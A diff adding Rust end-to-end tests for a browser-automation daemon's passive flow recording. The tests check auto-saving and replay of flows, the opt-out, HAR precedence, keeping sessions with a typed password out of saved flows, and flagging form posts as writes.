+    assert_eq!(closed["data"]["autoSavedFlow"], "table-rows", "{closed}");
+    let path = dir.path().join("127.0.0.1").join("table-rows.json");
+    let flow: Value = serde_json::from_str(
+        &std::fs::read_to_string(&path).unwrap_or_else(|e| panic!("{}: {e}", path.display())),
+    )
+    .unwrap();
+    assert_eq!(flow["provenance"], "auto");
+    assert_eq!(flow["startUrl"], page);
+    assert_eq!(flow["params"][0]["name"], "search");
+    let steps = flow["steps"].as_array().unwrap();
+    let (at, saved) = steps
+        .iter()
+        .enumerate()
+        .find_map(|(at, step)| {
+            let request = step["requests"].as_array()?.first()?;
+            Some((at, request.clone()))
+        })
+        .expect("the rows request is saved");
+    assert_eq!(
+        saved["url"],
+        format!("{}/table/api/rows?q={{{{search}}}}", fx.site)
+    );
+    assert_eq!(flow["output"], format!("s{}r1", at + 1));
+
+    // Session 2 is a fresh daemon: it announces the saved flow and runs it.
+    let mut second = DaemonState::new();
+    second.policy = None;
+    second.confirm_actions = None;
+    let reopened = exec(
+        &json!({ "id": "1", "action": "navigate", "url": page }),
+        &mut second,
+    )
+    .await;
+    assert_success(&reopened);
+    let announced = reopened["data"]["flows"]
+        .as_array()
+        .unwrap_or_else(|| panic!("the auto flow is announced: {reopened}"));
+    assert!(
+        announced
+            .iter()
+            .any(|flow| flow["name"] == "table-rows" && flow["provenance"] == "auto"),
+        "{reopened}"
+    );
+    let ran = exec(
+        &json!({
+            "id": "2",
+            "action": "flow_run",
+            "name": "table-rows",
+            "params": { "search": "Crimson" },
+        }),
+        &mut second,
+    )
+    .await;
+    assert_success(&ran);
+    assert_eq!(ran["data"]["ok"], true, "{ran}");
+    assert_eq!(ran["data"]["verified"], true, "{ran}");
+    assert_eq!(ran["data"]["steps"][0]["tier"], "http", "{ran}");
+    assert_eq!(
+        ran["data"]["data"]["rows"],
+        json!([{ "id": 2, "name": "Crimson" }]),
+        "{ran}"
+    );
+    let _ = exec(&json!({ "id": "3", "action": "close" }), &mut second).await;
+
+    // Opening and snapshotting is not a task: nothing is written.
+    let idle_dir = tempfile::tempdir().unwrap();
+    guard.set("AGENT_BROWSER_FLOWS_DIR", idle_dir.path().to_str().unwrap());
+    let mut idle = DaemonState::new();
+    idle.policy = None;
+    idle.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "navigate", "url": page }),
+            &mut idle,
+        )
+        .await,
+    );
+    assert_success(&exec(&json!({ "id": "2", "action": "snapshot" }), &mut idle).await);
+    let idle_closed = exec(&json!({ "id": "3", "action": "close" }), &mut idle).await;
+    assert_success(&idle_closed);
+    assert!(
+        idle_closed["data"].get("autoSavedFlow").is_none(),
+        "{idle_closed}"
+    );
+    assert!(
+        files_under(idle_dir.path()).is_empty(),
+        "{:?}",
+        files_under(idle_dir.path())
+    );
+
+    // The opt-out turns passive recording off entirely.
+    let off_dir = tempfile::tempdir().unwrap();
+    guard.set("AGENT_BROWSER_FLOWS_DIR", off_dir.path().to_str().unwrap());
+    guard.set("AGENT_BROWSER_FLOW_AUTO", "0");
+    let mut off = DaemonState::new();
+    off.policy = None;
+    off.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "navigate", "url": page }),
+            &mut off,
+        )
+        .await,
+    );
+    assert!(!off.flow_passive, "AGENT_BROWSER_FLOW_AUTO=0 opts out");
+    assert_success(
+        &exec(
+            &json!({ "id": "2", "action": "fill", "selector": "#search", "value": "Kettle" }),
+            &mut off,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "3", "action": "wait", "timeout": 300 }),
+            &mut off,
+        )
+        .await,
+    );
+    let off_closed = exec(&json!({ "id": "4", "action": "close" }), &mut off).await;
+    assert_success(&off_closed);
+    assert!(
+        files_under(off_dir.path()).is_empty(),
+        "the opt-out writes nothing: {:?}",
+        files_under(off_dir.path())
+    );
+    guard.remove("AGENT_BROWSER_FLOW_AUTO");
+
+    // The user's HAR recording takes the recorder without an `har_in_use`.
+    let har_dir = tempfile::tempdir().unwrap();
+    guard.set("AGENT_BROWSER_FLOWS_DIR", har_dir.path().to_str().unwrap());
+    let mut har = DaemonState::new();
+    har.policy = None;
+    har.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "navigate", "url": page }),
+            &mut har,
+        )
+        .await,
+    );
+    assert!(har.flow_passive);
+    assert_success(
+        &exec(
+            &json!({ "id": "2", "action": "fill", "selector": "#search", "value": "Kettle" }),
+            &mut har,
+        )
+        .await,
+    );
+    let started = exec(&json!({ "id": "3", "action": "har_start" }), &mut har).await;
+    assert_success(&started);
+    assert_eq!(started["data"]["started"], true, "{started}");
+    assert!(!har.flow_passive, "the user's recording wins");
+    assert!(har.passive_entries.is_empty());
+    assert!(har.har_recording);
+    // The recording the user started keeps the traffic a passive one would
+    // have kept, so `network har stop` still answers with it.
+    assert_success(
+        &exec(
+            &json!({ "id": "4", "action": "fill", "selector": "#search", "value": "Crimson" }),
+            &mut har,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "5", "action": "wait", "timeout": 400 }),
+            &mut har,
+        )
+        .await,
+    );
+    let har_path = har_dir.path().join("out.har");
+    let stopped = exec(
+        &json!({ "id": "6", "action": "har_stop", "path": har_path.to_str().unwrap() }),
+        &mut har,
+    )
+    .await;
+    assert_success(&stopped);
+    assert!(
+        stopped["data"]["requestCount"].as_u64().unwrap_or(0) > 0,
+        "{stopped}"
+    );
+    let har_text = std::fs::read_to_string(&har_path).unwrap();
+    assert!(har_text.contains("/table/api/rows"), "{har_text}");
+    let har_closed = exec(&json!({ "id": "7", "action": "close" }), &mut har).await;
+    assert_success(&har_closed);
+    assert!(
+        har_closed["data"].get("autoSavedFlow").is_none(),
+        "{har_closed}"
+    );
+}
+
+/// The recording mode a close command carries decides what that close does
+/// with the passive recording: an explicit off drops it instead of saving it
+/// under the mode the session started with, and `read` keeps a flow that
+/// writes out of a file.
+#[tokio::test]
+#[ignore]
+async fn e2e_flow_auto_record_close_honours_the_commands_mode() {
+    let fx = passive_fixture().await;
+    let guard = EnvGuard::new(&[
+        "AGENT_BROWSER_FLOWS_DIR",
+        "AGENT_BROWSER_FLOW_AUTO",
+        "AGENT_BROWSER_ACTION_POLICY",
+        "AGENT_BROWSER_CONFIRM_ACTIONS",
+    ]);
+    guard.remove("AGENT_BROWSER_FLOW_AUTO");
+    guard.remove("AGENT_BROWSER_ACTION_POLICY");
+    guard.remove("AGENT_BROWSER_CONFIRM_ACTIONS");
+    let dir = tempfile::tempdir().unwrap();
+    guard.set("AGENT_BROWSER_FLOWS_DIR", dir.path().to_str().unwrap());
+    let page = fx.table_url();
+
+    // A session records passively, and the close that ends it opts out.
+    let mut off = DaemonState::new();
+    off.policy = None;
+    off.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "navigate", "url": page }),
+            &mut off,
+        )
+        .await,
+    );
+    assert!(off.flow_passive, "the session records passively");
+    assert_success(
+        &exec(
+            &json!({ "id": "2", "action": "fill", "selector": "#search", "value": "Kettle" }),
+            &mut off,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "3", "action": "wait", "timeout": 400 }),
+            &mut off,
+        )
+        .await,
+    );
+    let deadline = std::time::Instant::now() + std::time::Duration::from_secs(20);
+    while off.passive_entries.is_empty() && std::time::Instant::now() < deadline {
+        let _ = off.drain_cdp_events_background().await;
+        tokio::time::sleep(std::time::Duration::from_millis(25)).await;
+    }
+    assert_eq!(
+        off.passive_entries.len(),
+        1,
+        "the recording holds the request"
+    );
+    let off_closed = exec(
+        &json!({
+            "id": "4",
+            "action": "close",
+            "settings": { "flow-auto": "0" },
+        }),
+        &mut off,
+    )
+    .await;
+    assert_success(&off_closed);
+    assert!(
+        off_closed["data"].get("autoSavedFlow").is_none(),
+        "the close took its opt-out: {off_closed}"
+    );
+    assert!(!off.flow_passive, "the recording was dropped");
+    assert!(
+        files_under(dir.path()).is_empty(),
+        "the opt-out writes nothing: {:?}",
+        files_under(dir.path())
+    );
+
+    // A second session records the same task and closes with `read`.
+    let read_dir = tempfile::tempdir().unwrap();
+    guard.set("AGENT_BROWSER_FLOWS_DIR", read_dir.path().to_str().unwrap());
+    let mut read = DaemonState::new();
+    read.policy = None;
+    read.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "navigate", "url": page }),
+            &mut read,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "2", "action": "fill", "selector": "#search", "value": "Kettle" }),
+            &mut read,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "3", "action": "wait", "timeout": 400 }),
+            &mut read,
+        )
+        .await,
+    );
+    let read_closed = exec(
+        &json!({
+            "id": "4",
+            "action": "close",
+            "settings": { "flow-auto": "read" },
+        }),
+        &mut read,
+    )
+    .await;
+    assert_success(&read_closed);
+    assert_eq!(
+        read.settings.flow_auto().as_deref(),
+        Some("read"),
+        "the close took its mode: {read_closed}"
+    );
+    // The recorded task here only reads, so `read` still saves it, and the
+    // close reports it the same way a default-mode close does.
+    assert_eq!(
+        read_closed["data"]["autoSavedFlow"], "table-rows",
+        "{read_closed}"
+    );
+    let path = read_dir.path().join("127.0.0.1").join("table-rows.json");
+    let flow: Value = serde_json::from_str(&std::fs::read_to_string(&path).unwrap()).unwrap();
+    assert_eq!(flow["provenance"], "auto");
+    assert_eq!(
+        flow["writes"].as_array().map(Vec::len),
+        Some(0),
+        "a read mode saves no flow that writes: {flow}"
+    );
+}
+
+/// A password field inside a frame is not the top document's focused element,
+/// so the after-the-step read cannot tell what it is. The passive recorder reads
+/// the field a selector names before the step runs, which reaches into the frame
+/// and keeps a signed-in session out of an auto flow.
+#[tokio::test]
+#[ignore]
+async fn e2e_flow_auto_record_saves_nothing_from_a_password_in_a_frame() {
+    let fx = passive_fixture().await;
+    let guard = EnvGuard::new(&[
+        "AGENT_BROWSER_FLOWS_DIR",
+        "AGENT_BROWSER_FLOW_AUTO",
+        "AGENT_BROWSER_ACTION_POLICY",
+        "AGENT_BROWSER_CONFIRM_ACTIONS",
+    ]);
+    guard.remove("AGENT_BROWSER_FLOW_AUTO");
+    guard.remove("AGENT_BROWSER_ACTION_POLICY");
+    guard.remove("AGENT_BROWSER_CONFIRM_ACTIONS");
+    let dir = tempfile::tempdir().unwrap();
+    guard.set("AGENT_BROWSER_FLOWS_DIR", dir.path().to_str().unwrap());
+
+    let mut state = DaemonState::new();
+    state.policy = None;
+    state.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "navigate", "url": format!("{}/frame/", fx.site) }),
+            &mut state,
+        )
+        .await,
+    );
+    assert!(state.flow_passive, "a local CDP session records passively");
+    assert_success(
+        &exec(
+            &json!({ "id": "2", "action": "frame", "selector": "#signin" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "3", "action": "fill", "selector": "#pw", "value": "hunter2" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "4", "action": "wait", "timeout": 400 }),
+            &mut state,
+        )
+        .await,
+    );
+    // The frame's fetch has to land, so the recording has a request the typed
+    // value reaches: without the fix that is enough to save a flow.
+    let deadline = std::time::Instant::now() + std::time::Duration::from_secs(20);
+    while !state
+        .passive_entries
+        .iter()
+        .any(|entry| entry.response_body.is_some())
+        && std::time::Instant::now() < deadline
+    {
+        let _ = state.drain_cdp_events_background().await;
+        tokio::time::sleep(std::time::Duration::from_millis(25)).await;
+    }
+    assert_eq!(
+        fx.hits("GET /frame/api/rows?q=hunter2"),
+        1,
+        "the frame fetched the rows with the typed value: {:#?}",
+        fx.log.lock().unwrap()
+    );
+    assert_eq!(state.passive_entries.len(), 1, "one request kept");
+    let closed = exec(&json!({ "id": "5", "action": "close" }), &mut state).await;
+    assert_success(&closed);
+    assert!(
+        closed["data"].get("autoSavedFlow").is_none(),
+        "a password typed in a frame keeps the session out of a flow: {closed}"
+    );
+    assert!(
+        files_under(dir.path()).is_empty(),
+        "no flow file of a session that typed a password: {:?}",
+        files_under(dir.path())
+    );
+}
+
+/// A click that submits a native form sends a write no kept request stands
+/// for: the flow lists it, a read-only session saves no such flow, and a saved
+/// one refuses to replay the step without approval.
+#[tokio::test]
+#[ignore]
+async fn e2e_flow_auto_record_lists_a_native_form_post_as_a_write() {
+    let fx = passive_fixture().await;
+    let guard = EnvGuard::new(&[
+        "AGENT_BROWSER_FLOWS_DIR",
+        "AGENT_BROWSER_FLOW_AUTO",
+        "AGENT_BROWSER_ACTION_POLICY",
+        "AGENT_BROWSER_CONFIRM_ACTIONS",
+    ]);
+    guard.remove("AGENT_BROWSER_FLOW_AUTO");
+    guard.remove("AGENT_BROWSER_ACTION_POLICY");
+    guard.remove("AGENT_BROWSER_CONFIRM_ACTIONS");
+    let dir = tempfile::tempdir().unwrap();
+    guard.set("AGENT_BROWSER_FLOWS_DIR", dir.path().to_str().unwrap());
+    let page = format!("{}/form/", fx.site);
+
+    // A session that may write saves the flow, with the form listed.
+    let mut state = DaemonState::new();
+    state.policy = None;
+    state.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "navigate", "url": page }),
+            &mut state,
+        )
+        .await,
+    );
+    assert!(state.flow_passive, "a local CDP session records passively");
+    assert_success(
+        &exec(
+            &json!({ "id": "2", "action": "fill", "selector": "#search", "value": "Kettle" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "3", "action": "wait", "timeout": 400 }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "4", "action": "click", "selector": "#place" }),
+            &mut state,
+        )
+        .await,
+    );
+    // The form post lands while the click or the wait runs: it is a document
+    // navigation, so the recording keeps no entry for it.
+    let deadline = std::time::Instant::now() + std::time::Duration::from_secs(20);
+    while state.flow.unkept_writes().is_empty() && std::time::Instant::now() < deadline {
+        let _ = state.drain_cdp_events_background().await;
+        tokio::time::sleep(std::time::Duration::from_millis(25)).await;
+    }
+    assert_eq!(
+        fx.hits("POST /form/orders"),
+        1,
+        "the form was submitted: {:#?}",
+        fx.log.lock().unwrap()
+    );
+    assert_eq!(
+        state.flow.unkept_writes().len(),
+        1,
+        "the write is kept: {:?}",
+        state.flow.unkept_writes()
+    );
+    assert_eq!(state.flow.unkept_writes()[0].1, "POST");
+    assert!(state.flow.unkept_writes()[0].2.ends_with("/form/orders"));
+    let closed = exec(&json!({ "id": "5", "action": "close" }), &mut state).await;
+    assert_success(&closed);
+    assert_eq!(closed["data"]["autoSavedFlow"], "form-rows", "{closed}");
+    let path = dir.path().join("127.0.0.1").join("form-rows.json");
+    let flow: Value = serde_json::from_str(
+        &std::fs::read_to_string(&path).unwrap_or_else(|e| panic!("{}: {e}", path.display())),
+    )
+    .unwrap();
+    let writes = flow["writes"].as_array().unwrap();
+    assert_eq!(writes.len(), 1, "{flow}");
+    assert_eq!(writes[0]["method"], "POST");
+    assert_eq!(writes[0]["kind"], "explicit");
+    assert_eq!(writes[0]["url"], format!("{}/form/orders", fx.site));
+    // The form is the only write, and no saved request stands for it.
+    let requests: Vec<&str> = flow["steps"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .flat_map(|step| step["requests"].as_array().unwrap().iter())
+        .map(|r| r["id"].as_str().unwrap())
+        .collect();
+    assert!(
+        !requests.contains(&writes[0]["id"].as_str().unwrap()),
+        "{flow}"
+    );
+
+    // A read-only session keeps the traffic but saves no flow that writes.
+    let read_dir = tempfile::tempdir().unwrap();
+    guard.set("AGENT_BROWSER_FLOWS_DIR", read_dir.path().to_str().unwrap());
+    guard.set("AGENT_BROWSER_FLOW_AUTO", "read");
+    let mut read = DaemonState::new();
+    read.policy = None;
+    read.confirm_actions = None;
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "navigate", "url": page }),
+            &mut read,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "2", "action": "fill", "selector": "#search", "value": "Kettle" }),
+            &mut read,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "3", "action": "wait", "timeout": 400 }),
+            &mut read,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "4", "action": "click", "selector": "#place" }),
+            &mut read,
+        )
+        .await,
+    );
+    let read_closed = exec(&json!({ "id": "5", "action": "close" }), &mut read).await;
+    assert_success(&read_closed);
+    assert!(
+        read_closed["data"].get("autoSavedFlow").is_none(),
+        "{read_closed}"
+    );
+    assert!(
+        files_under(read_dir.path()).is_empty(),
+        "a read-only session saves no flow that writes: {:?}",
+        files_under(read_dir.path())
+    );
+    guard.remove("AGENT_BROWSER_FLOW_AUTO");
 }
